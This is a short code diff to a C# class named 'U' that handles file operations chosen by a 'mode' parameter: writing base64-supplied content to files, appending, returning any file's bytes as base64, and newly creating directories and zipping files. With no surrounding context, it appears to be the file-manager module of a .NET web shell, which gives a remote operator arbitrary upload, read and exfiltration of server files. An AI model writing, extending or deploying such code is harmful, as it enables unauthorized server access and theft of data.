@@ -87,7 +87,17 @@ public class U
             else if (mode == "createFile") { FileStream fs = File.Create(path); fs.Close(); msg = "ok"; }
             else if (mode == "create") { File.WriteAllBytes(path, Convert.FromBase64String(p.ContainsKey("content") ? p["content"] : "")); msg = "ok"; }
             else if (mode == "append") { byte[] b = Convert.FromBase64String(p.ContainsKey("content") ? p["content"] : ""); FileStream fs = new FileStream(path, FileMode.Append, FileAccess.Write); fs.Write(b, 0, b.Length); fs.Close(); msg = "ok"; }
-            else if (mode == "compress") { msg = "ok"; }
+            else if (mode == "createDirectory") { Directory.CreateDirectory(path); msg = "ok"; }
+            else if (mode == "compress")
+            {
+                string zip = path + ".zip";
+                if (File.Exists(zip)) { File.Delete(zip); }
+                using (System.IO.Compression.ZipArchive za = System.IO.Compression.ZipFile.Open(zip, System.IO.Compression.ZipArchiveMode.Create))
+                {
+                    System.IO.Compression.ZipFileExtensions.CreateEntryFromFile(za, path, Path.GetFileName(path));
+                }
+                msg = "ok";
+            }
             else if (mode == "download") { msg = Convert.ToBase64String(File.ReadAllBytes(path)); }
             else if (mode == "check") { msg = "ok"; }
             else { msg = "unsupported:" + mode; }
